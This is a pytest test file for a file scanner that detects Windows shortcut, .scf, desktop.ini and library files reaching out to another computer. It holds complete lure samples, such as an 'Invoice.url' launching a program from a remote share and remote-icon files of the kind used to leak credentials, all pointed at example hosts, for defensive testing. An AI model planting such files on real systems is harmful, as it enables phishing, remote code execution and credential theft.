@@ -1,0 +1,116 @@
+"""Windows shell files that reach out to another computer (.url, .scf, .library-ms). Harmless samples:
+the servers are reserved example names and nothing is opened."""
+import pytest
+
+from zscan import shellfiles
+from zscan.scanner import Scanner
+from zscan.yara_engine import YaraEngine
+
+
+@pytest.fixture(scope="module")
+def scanner():
+    return Scanner(YaraEngine(community=False))
+
+
+def scan(scanner, tmp_path, name, data):
+    p = tmp_path / name
+    p.write_bytes(data)
+    return scanner.scan_file(p)
+
+
+def shell(rep):
+    return [(f.title, f.severity) for f in rep.findings if f.source == "shellfile"]
+
+
+@pytest.mark.parametrize("loc,host", [
+    (r"\\files.example.net\share\a.exe", "files.example.net"),
+    (r"\\files.example.net@SSL@443\DavWWWRoot\a.exe", "files.example.net"),
+    ("file://files.example.net/share/a.exe", "files.example.net"),
+    ("file:////files.example.net/share/a.exe", "files.example.net"),
+    (r"file:\\files.example.net\share\a.exe", "files.example.net"),
+    ("file:///C:/Windows/notepad.exe", ""),
+    ("file:///home/me/a.txt", ""),
+    ("file://localhost/C:/a.exe", ""),
+    (r"C:\Windows\System32\shell32.dll", ""),
+    (r"\\?\C:\a.exe", ""),
+    (r"\\.\pipe\x", ""),
+    ("https://example.com/", ""),
+])
+def test_remote_host(loc, host):
+    assert shellfiles.remote_host(loc) == host
+
+
+def test_url_to_program_on_share_is_high(scanner, tmp_path):
+    data = b"[InternetShortcut]\r\nURL=file://files.example.net/share/Invoice.exe\r\nIconIndex=3\r\n"
+    rep = scan(scanner, tmp_path, "Invoice.url", data)
+    assert shell(rep) == [("Internet shortcut opens a program from another computer", 4)]
+    assert rep.verdict != "clean"
+
+
+def test_url_with_search_ms_is_high(scanner, tmp_path):
+    data = b"[InternetShortcut]\nURL=search-ms:query=invoice&crumb=location:\\\\files.example.net@80\\docs\n"
+    assert shell(scan(scanner, tmp_path, "docs.url", data)) == [
+        ("Internet shortcut starts a Windows handler instead of a web page", 4)]
+
+
+def test_remote_icon_is_med(scanner, tmp_path):
+    data = (b"[InternetShortcut]\nURL=https://example.com/\nIconFile=\\\\files.example.net\\icons\\a.ico\n"
+            b"IconIndex=1\n")
+    [(title, sev)] = shell(scan(scanner, tmp_path, "site.url", data))
+    assert sev == 3 and "icon from another computer" in title
+
+
+def test_scf_with_remote_icon(scanner, tmp_path):
+    data = b"[Shell]\r\nCommand=2\r\nIconFile=\\\\192.0.2.10\\share\\x.ico\r\n[Taskbar]\r\nCommand=ToggleDesktop\r\n"
+    [(title, sev)] = shell(scan(scanner, tmp_path, "@readme.scf", data))
+    assert sev == 3 and title.startswith("Explorer command file")
+
+
+def test_desktop_ini_utf16(scanner, tmp_path):
+    text = "[.ShellClassInfo]\r\nIconResource=\\\\files.example.net\\x\\y.ico,0\r\n"
+    rep = scan(scanner, tmp_path, "desktop.ini", b"\xff\xfe" + text.encode("utf-16-le"))
+    assert [s for _, s in shell(rep)] == [3]
+
+
+LIBRARY = """<?xml version="1.0" encoding="UTF-8"?>
+<libraryDescription xmlns="http://schemas.microsoft.com/windows/2009/library">
+<name>@windows.storage.dll,-34582</name><version>6</version>
+<searchConnectorDescriptionList><searchConnectorDescription><isDefaultSaveLocation>true</isDefaultSaveLocation>
+<simpleLocation><url>%s</url></simpleLocation></searchConnectorDescription></searchConnectorDescriptionList>
+</libraryDescription>"""
+
+
+def test_library_on_webdav_is_high(scanner, tmp_path):
+    rep = scan(scanner, tmp_path, "Documents.library-ms", (LIBRARY % "https://files.example.net@443/dav").encode())
+    assert shell(rep) == [("Windows library file (.library-ms) shows a folder from another computer", 4)]
+
+
+def test_search_connector_on_share_is_high(scanner, tmp_path):
+    data = ('<?xml version="1.0" encoding="UTF-8"?><searchConnectorDescription xmlns="x">'
+            '<simpleLocation><url>\\\\files.example.net\\docs</url></simpleLocation></searchConnectorDescription>')
+    [(title, sev)] = shell(scan(scanner, tmp_path, "docs.searchConnector-ms", data.encode()))
+    assert sev == 4 and title.startswith("Search connector file")
+
+
+@pytest.mark.parametrize("name,data", [
+    ("site.url", b"[InternetShortcut]\r\nURL=https://www.example.com/\r\nIconFile=C:\\Windows\\a.ico\r\n"),
+    ("local.url", b"[InternetShortcut]\nURL=file:///C:/Users/me/Documents/report.pdf\n"),
+    ("desktop.ini", b"[.ShellClassInfo]\r\nIconResource=C:\\Windows\\System32\\imageres.dll,-3\r\n"),
+    ("Music.library-ms", (LIBRARY % "knownfolder:{4BD8D571-6D19-48D3-BE97-422220080E43}").encode()),
+    ("notes.ini", b"[server]\nurl=\\\\files.example.net\\share\n"),
+])
+def test_ordinary_files_stay_quiet(scanner, tmp_path, name, data):
+    assert shell(scan(scanner, tmp_path, name, data)) == []
+
+
+def test_inside_a_zip(scanner, tmp_path):
+    import io
+    import zipfile
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w") as z:
+        z.writestr("Invoice.url", "[InternetShortcut]\nURL=file://files.example.net/s/Invoice.js\n")
+    rep = scan(scanner, tmp_path, "mail.zip", buf.getvalue())
+    [child] = rep.children
+    assert child.path.endswith("!Invoice.url")
+    assert ("Internet shortcut opens a program from another computer", 4) in shell(child)
+    assert rep.verdict != "clean"
